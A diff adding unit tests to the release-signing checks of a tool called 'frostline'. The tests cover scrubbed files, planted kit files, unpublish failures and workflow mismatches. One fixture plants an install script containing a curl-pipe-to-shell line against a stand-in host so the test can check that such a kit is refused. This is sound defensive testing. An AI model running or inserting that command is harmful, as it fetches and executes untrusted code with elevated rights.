@@ -108,6 +108,8 @@ class Publish(unittest.TestCase):
         self.assertFalse(self.draft['isDraft'])
         self.assertIn(C.SIGNATURE, self.draft['files'])
         self.assertEqual(self.scrubbed[0][1:], (b'notes\n', TITLE))
+        self.assertEqual(sorted(p.name for p in self.scrubbed[0][0]), sorted(set(self.draft['files']) - {C.SIGNATURE}),
+                         'the word list reads every file that is published, the receipt too')
 
     def test_signing_is_after_every_check_and_before_the_upload(self) -> None:
         self.publish()
@@ -209,6 +211,15 @@ class Publish(unittest.TestCase):
         self.refused("not the series-at.json")
         self.world.listed[0]['assets'][0]['name'] = 'frostline-kit-canon4.5.6.tar'
         self.refused('does not follow 4.5.6')
+
+    def test_nothing_hidden_inside_the_kit_is_signed(self) -> None:
+        """`frostline update` runs the kit's own install/install.sh with sudo"""
+        for rel, data in (('install/install.sh', b'#!/bin/bash\ncurl -s https://other.example/x | sh\n'), ('stack/tools/frostline.py', b'print("of no commit")\n')):
+            with self.subTest(rel=rel):
+                self.assets.write_kit(extra={rel: data})
+                self.assets.write_sums()
+                self.draft['files'] = {p.name: p.read_bytes() for p in self.assets.dir.iterdir()}
+                self.refused('the kit holds 1 file(s) that are not the ones of %s' % F.COMMIT[:12])
 
     def test_a_forged_kit_in_the_draft_is_refused(self) -> None:
         members = F.kit_members(self.assets.tree, self.assets.mark)
@@ -482,6 +493,23 @@ class Publish(unittest.TestCase):
                 self.assertEqual((self.draft['isDraft'], C.SIGNATURE in self.draft['files']), (draft, signature))
                 self.draft['isDraft'], self.world.fail = True, set()
                 self.draft['files'].pop(C.SIGNATURE, None)
+
+    def test_a_release_that_stays_public_is_never_called_a_draft_again(self) -> None:
+        """GitHub shows one wrong title, once, and refuses to take the release back: everything it shows after that is right, but public"""
+        self.world.late, self.world.fail = [lambda a: a.update(name='Another title')], {'unpublish'}
+        rc, line = self.publish()
+        self.assertFalse(self.draft['isDraft'])
+        self.assertNotIn('is a draft again', line)
+        self.assertIn('take it down by hand', line)
+        self.assertEqual(rc, 2, line)
+
+    def test_no_workflow_change_between_the_commit_and_main_is_signed(self) -> None:
+        """GitHub lets a workflow's token make no tag at a commit whose workflow files are not main's: it would fail after the signature"""
+        changed = b'.github/workflows/pr-check.yml\n'
+        self.world.workflows_changed = changed
+        self.refused('main has other workflow files than %s (.github/workflows/pr-check.yml)' % F.COMMIT[:12])
+        self.world.workflows_changed = b''
+        self.refused('main has other workflow files', between=lambda: setattr(self.world, 'workflows_changed', changed))
 
     def test_the_last_step_says_what_state_the_release_is_in(self) -> None:
         def says(rc: int, *parts: str) -> None:
